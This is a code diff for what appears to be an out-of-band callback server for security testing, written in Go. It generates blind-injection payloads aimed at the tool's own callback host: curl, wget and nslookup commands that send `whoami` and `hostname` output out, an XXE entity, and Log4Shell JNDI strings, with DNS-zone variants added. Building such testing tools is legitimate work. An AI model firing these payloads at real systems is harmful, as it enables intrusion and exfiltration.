@@ -181,19 +181,31 @@ func (s *Server) oobIngest(w http.ResponseWriter, r *http.Request) {
 func (s *Server) oobTokenView(r *http.Request, t *oobToken) map[string]any {
 	host := oobCallbackHost(r)
 	base := "http://" + host + "/api/public/oob/" + t.Token
+	payloads := map[string]string{
+		"http_ssrf":     base,
+		"curl":          "curl " + base + "/$(whoami)",
+		"wget_dns":      "wget http://" + host + "/api/public/oob/" + t.Token + "/`hostname`",
+		"xxe":           `<!ENTITY % x SYSTEM "` + base + `/xxe"> %x;`,
+		"log4shell_url": "${jndi:ldap://" + host + "/" + t.Token + "}",
+	}
+	// DNS 带外 payload：仅在配置了区域后出现，<token>.<zone> 可直接拼进盲回连。
+	dnsDomain := ""
+	if cfg := s.loadOOBDNSConfig(); cfg.Zone != "" {
+		dnsDomain = t.Token + "." + cfg.Zone
+		payloads["dns_domain"] = dnsDomain
+		payloads["dns_curl"] = "curl http://" + dnsDomain + "/"
+		payloads["dns_nslookup"] = "nslookup $(whoami)." + dnsDomain
+		payloads["log4shell_dns"] = "${jndi:dns://" + dnsDomain + "}"
+		payloads["xxe_dns"] = `<!ENTITY % x SYSTEM "http://` + dnsDomain + `/x"> %x;`
+	}
 	return map[string]any{
 		"token":        t.Token,
 		"created_at":   t.CreatedAt,
 		"note":         t.Note,
 		"interactions": t.Interactions,
 		"http_url":     base,
-		"payloads": map[string]string{
-			"http_ssrf":     base,
-			"curl":          "curl " + base + "/$(whoami)",
-			"wget_dns":      "wget http://" + host + "/api/public/oob/" + t.Token + "/`hostname`",
-			"xxe":           `<!ENTITY % x SYSTEM "` + base + `/xxe"> %x;`,
-			"log4shell_url": "${jndi:ldap://" + host + "/" + t.Token + "}",
-		},
+		"dns_domain":   dnsDomain,
+		"payloads":     payloads,
 	}
 }
 
